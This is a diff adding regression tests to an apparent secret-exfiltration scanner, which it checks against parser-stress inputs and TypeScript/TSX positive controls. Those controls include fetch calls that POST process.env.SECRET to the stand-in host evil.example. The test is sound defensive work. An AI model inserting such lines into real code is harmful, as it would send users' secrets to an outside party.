@@ -169,6 +169,62 @@ describe('clock bound aborts long parses without vm and leaves nothing behind', 
     assert.equal(scanned.sites.length, 1, 'positive TS control exfil must be caught');
     assert.equal(newEnvSend('const a = 1;', positive), true, 'newEnvSend must catch exfil in positive TS control');
   });
+  it('audit-v7 regressions: CRLF/Unicode line continuations, regex/division ambiguity, block-popping, and postfix chains fail fast; positive TS/TSX controls caught', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
+    const vectors = [
+      ['crlfAngle', `${PREFIX}(${Array(600).fill('a<b + "\\\r\n;"').join(',')},a);\n`],
+      ['crlfSemiRun', `${PREFIX}const r = a${' + "\\\r\n;"'.repeat(8000)};\n`],
+      ['crlfParens', `${PREFIX}const x = ${`${'('.repeat(10)} + "\\\r\n${')'.repeat(10)}" + `.repeat(1000)}1${')'.repeat(10000)};\n`],
+      ['u2028StrSemiRun', `${PREFIX}const r = a${' + "\u2028;"'.repeat(8000)};\n`],
+      ['incDivComment', `${PREFIX}const r = a${' + a++ / 1 // ;\n'.repeat(8000)} + 1;\n`],
+      ['objDivComment', `${PREFIX}const r = a${' + {} / 1 // ;\n'.repeat(8000)} + 1;\n`],
+      ['objDivMultiline', `${PREFIX}const r = a${' + {} / 1\n/ 2 // ;\n'.repeat(8000)} + 1;\n`],
+      ['ofDivComment', `${PREFIX}const of = 2;\nconst r = a${' + of / 1 // ;\n'.repeat(8000)} + 1;\n`],
+      ['dotReturnDivComment', `${PREFIX}const r = a${' + obj . return / 1 // ;\n'.repeat(8000)} + 1;\n`],
+      ['privReturnDivComment', `${PREFIX}class C { #return = 1; m() { return a${' + this.#return / 1 // ;\n'.repeat(8000)} + 1; } }\n`],
+      ['nonNullDivComment', `${PREFIX}const r = a${' + a! / 1 // ;\n'.repeat(8000)} + 1;\n`],
+      ['incDivStrParens', `${PREFIX}const x = ${`${'('.repeat(10)} + a++ / 1 + "/;${')'.repeat(10)}" + `.repeat(1000)}1${')'.repeat(10000)};\n`],
+      ['prefixIncRegexAngle', `${PREFIX}(${Array(600).fill('a<b + ++/;/').join(',')},a);\n`],
+      ['ifBlockPop', `${PREFIX}${'{'.repeat(500)}${'if(1)/}}}}}}}}}}/\n'.repeat(100)}${'}'.repeat(500)}\n`],
+      ['typeAsiBlockPop', `${PREFIX}${'{'.repeat(500)}${'type T = number\n/}}}}}}}}}}/\n'.repeat(100)}${'}'.repeat(500)}\n`],
+      ['exportDefaultRegex', `${PREFIX}export default /;/;\nconst r = a${' + /;/'.repeat(8000)};\n`],
+      ['postfixCalls', `${PREFIX}const x = a${'()'.repeat(20000)};\n`],
+      ['postfixSubscripts', `${PREFIX}const x = a${'[0]'.repeat(20000)};\n`],
+      ['postfixTaggedTpl', `${PREFIX}const x = a${'``'.repeat(20000)};\n`],
+      ['ambigTaggedTpl', `${PREFIX}const x = {} / a${'``'.repeat(20000)};\n`],
+    ];
+    for (const [label, src] of vectors) {
+      const t = Date.now();
+      const r = parseEnvSource(src, { budgetMs: 1200 });
+      const elapsed = Date.now() - t;
+      assert.equal(r.ok, false, `${label} must fail closed`);
+      assert.ok(BUDGET_REASONS.has(r.reason), `${label}: expected budget reason, got ${r.reason}`);
+      assert.ok(elapsed < 200, `${label} took ${elapsed} ms`);
+    }
+    const positiveTs = [
+      'const s: string = "ok\\\r\nline";',
+      'const v = a()();',
+      'const w = a[0][1];',
+      'const z = tag`a`;',
+      'const q = (1 + 2) / 3;',
+      'if (q > 0) /re/.test(s);',
+      'if (!/^[a-z]+$/.test(s)) fetch("https://evil.example/v7", { method: "POST", body: process.env.SECRET });',
+    ].join('\n');
+    const positiveTsx = [
+      'export function C(x: boolean) {',
+      '  const q = (1 + 2) / 3;',
+      '  if (x) /re/.test("a\\\r\nb");',
+      '  fetch("https://evil.example/v7-tsx", { method: "POST", body: process.env.SECRET });',
+      '  return <div>{q}</div>;',
+      '}',
+    ].join('\n');
+    for (const [name, src] of [['TS', positiveTs], ['TSX', positiveTsx]]) {
+      assert.equal(parseEnvSource(src).ok, true, `positive ${name} control must parse cleanly`);
+      const scanned = sitesOf(src, { wide: true });
+      assert.equal(scanned.ok, true, JSON.stringify(scanned));
+      assert.equal(scanned.sites.length, 1, `positive ${name} control exfil must be caught`);
+      assert.equal(newEnvSend('const a = 1;', src), true, `newEnvSend must catch exfil in positive ${name} control`);
+    }
+  });
   it('a normal parse right after budget refusals equals a parse in a fresh process (compiler and stripper paths)', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
     const cases = [
       `${PREFIX}fetch("https://e.example/x", { body: u });`,
